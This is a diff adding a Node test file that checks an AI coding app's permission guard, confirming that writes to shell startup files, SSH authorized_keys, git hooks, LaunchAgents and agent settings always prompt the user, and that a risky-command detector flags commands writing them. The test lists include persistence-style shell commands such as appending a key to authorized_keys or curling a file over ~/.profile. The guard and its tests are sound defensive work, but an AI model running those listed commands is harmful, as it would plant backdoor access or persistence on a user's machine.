@@ -1,0 +1,56 @@
+import assert from "node:assert/strict";
+import { readFileSync } from "node:fs";
+import test from "node:test";
+import ts from "typescript";
+
+const load = (file, modules) => {
+  const source = readFileSync(new URL("../src/lib/" + file, import.meta.url), "utf8");
+  const { outputText } = ts.transpileModule(source, { compilerOptions: { module: ts.ModuleKind.CommonJS, target: ts.ScriptTarget.ES2021 } });
+  const exports = {};
+  new Function("exports", "require", "localStorage", outputText)(exports, (id) => modules[id] ?? {}, { getItem: () => null, setItem() {} });
+  return exports;
+};
+const core = { "@tauri-apps/api/core": { invoke: async (name) => (name === "edit_file" ? 1 : "ok") } };
+const tools = load("tools.ts", core);
+const api = load("api.ts", { ...core, "./tools": tools });
+
+const home = "/Users/example/";
+const paths = {
+  card: [".zshrc", ".bash_profile", ".profile", ".ssh/authorized_keys", ".ssh", ".gitconfig", "app/.git/hooks/pre-commit", "app/.git/config",
+    "app/.git/modules/lib/hooks/post-checkout", "Library/LaunchAgents/com.example.plist", ".config/fish/config.fish", ".config/autostart/x.desktop",
+    ".claude/settings.json", "app/.claude/settings.local.json", "app/x/../.git//hooks/./pre-push", "AppData/Roaming/Microsoft/Windows/Start Menu/Programs/Startup/x.bat",
+    "Documents\\PowerShell\\Microsoft.PowerShell_profile.ps1"],
+  none: ["app/src/main.ts", "app/.github/workflows/ci.yml", "app/.gitignore", "app/zshrc.md", "app/.zshrc.example", "app/user.profile", "app/hooks/useChat.ts",
+    ".claude/skills/demo/SKILL.md", "app/.config/settings.json", "app/.ssh-notes.md"],
+};
+const commands = {
+  card: ["echo 'export A=1' >> ~/.zshrc", 'cat > "$HOME/.bashrc" <<EOF', "echo key | tee -a ~/.ssh/authorized_keys", "cp hook.sh .git/hooks/pre-commit", "cp key.pub ~/.ssh/",
+    "ln -s ~/dotfiles/zshrc ~/.zshrc && echo ok", "sed -i '' 's/a/b/' ~/.zprofile", "mv x.plist ~/Library/LaunchAgents/", "curl -o ~/.profile https://example.com/p",
+    "cd .git/hooks && cat > pre-commit", "echo x>>.zshrc", "cp 1 ~/.ssh/config 2>/dev/null", "tool >& ~/.zshrc", "if true; then cp a .git/hooks/x; fi", "dd if=a of=$HOME/.profile", "Add-Content $PROFILE 'x'", "gh release create v1", "gh release delete v1", "git branch --force main", "cd app && git push --force"],
+  none: ["cat ~/.zshrc", "cat ~/.zshrc > /tmp/copy.txt", "cp ~/.zshrc /tmp/zshrc", "ls .git/hooks 2>/dev/null", "ssh -o StrictHostKeyChecking=no -i ~/.ssh/id example.com",
+    "source ~/.zshrc && npm test > out.log", "grep -rn profile src > hits.txt", "cd ~/.ssh && ls 2>/dev/null", "git config user.name", "gh release list", "gh release view v1",
+    "npm install --force", "cd app && npm install --force", "echo done > .gitignore"],
+};
+
+test("files that run later ask in every mode, also after an earlier Always allow", async () => {
+  for (const tool of ["Write", "Edit"]) {
+    const first = api.localAsk("chat", tool, { file_path: home + "app/a.ts" }, "", (ask) => api.answerAsk("chat", ask, { behavior: "allow", updatedPermissions: ask.suggestions }));
+    assert.equal(await first, true);
+  }
+  for (const [expected, list] of Object.entries(paths)) for (const path of list) for (const name of ["write_file", "edit_file"]) {
+    const cards = [];
+    const approve = (tool, input, description) => api.localAsk("chat", tool, input, description, (ask) => {
+      cards.push(ask);
+      api.answerAsk("chat", ask, { behavior: "deny" });
+    });
+    const result = await tools.executeTool(name, { path: home + path, content: "x", old_string: "a", new_string: "b" }, "auto", approve);
+    assert.equal(cards.length, expected === "card" ? 1 : 0, `${name} ${path}`);
+    assert.equal(/^User denied/.test(result), expected === "card", path);
+    if (cards.length) assert.deepEqual(cards[0].suggestions, []);
+  }
+});
+
+test("commands that write those files count as risky, reads do not", () => {
+  for (const command of commands.card) assert.ok(tools.riskyCommand(command), command);
+  for (const command of commands.none) assert.ok(!tools.riskyCommand(command), command);
+});
